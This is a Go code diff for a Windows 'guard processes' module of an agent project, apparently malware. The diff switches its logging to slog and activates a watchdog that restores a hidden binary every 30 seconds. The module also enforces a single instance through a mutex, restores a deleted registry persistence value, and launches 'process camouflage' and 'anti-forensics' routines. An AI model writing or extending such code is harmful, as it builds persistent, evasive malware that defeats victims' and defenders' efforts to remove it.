@@ -4,8 +4,8 @@
 package guardprocesses
 
 import (
-	"Billy/agent/internal/logger"
 	"Billy/pkg/constants"
+	"log/slog"
 	"os"
 	"os/exec"
 	"path/filepath"
@@ -24,7 +24,7 @@ func newGuardProcesses() GuardProcesses {
 }
 
 func (g *windowsGuardProcesses) BackgroundTasks() {
-	logger.Info("[*] Stage 7: Launching background tasks (Windows)")
+	slog.Info("[*] Stage 4: Launching background tasks (Windows)")
 
 	go g.goroutine1_Watchdog()
 	go g.goroutine2_MutexCheck()
@@ -32,7 +32,7 @@ func (g *windowsGuardProcesses) BackgroundTasks() {
 	go g.goroutine4_ProcessCamouflage()
 	go g.goroutine5_AntiForensics()
 
-	logger.Info("[+] All background tasks running")
+	slog.Info("[+] All background tasks running")
 }
 
 func (g *windowsGuardProcesses) goroutine1_Watchdog() {
@@ -40,15 +40,14 @@ func (g *windowsGuardProcesses) goroutine1_Watchdog() {
 		time.Sleep(30 * time.Second)
 
 		if _, err := os.Stat(constants.HiddenPath_Windows); os.IsNotExist(err) {
-			logger.Info("[!] Watchdog: Binary missing, restoring...")
-			continue
+			slog.Info("[!] Watchdog: Binary missing, restoring...")
+			restoreBinaryWindows()
 		}
 
 	}
 }
 
 func restoreBinaryWindows() {
-	logger.Info("+++++++++++++++++++++")
 	selfExe, err := os.Executable()
 	if err != nil {
 		return
@@ -78,7 +77,7 @@ func (g *windowsGuardProcesses) goroutine2_MutexCheck() {
 	handle, _, _ := procCreateMutex.Call(0, 0, uintptr(unsafe.Pointer(mutexName)))
 
 	if handle == 0 {
-		logger.Info("[!] Another instance detected, exiting")
+		slog.Info("[!] Another instance detected, exiting")
 		os.Exit(0)
 	}
 
@@ -107,7 +106,7 @@ func (g *windowsGuardProcesses) goroutine3_RegistryWatchdog() {
 		key.Close()
 
 		if err != nil || !strings.Contains(value, constants.PersistenceName_Windows) {
-			logger.Info("[!] Registry key missing, restoring...")
+			slog.Info("[!] Registry key missing, restoring...")
 			key, _ := registry.OpenKey(
 				registry.CURRENT_USER,
 				keyPath,
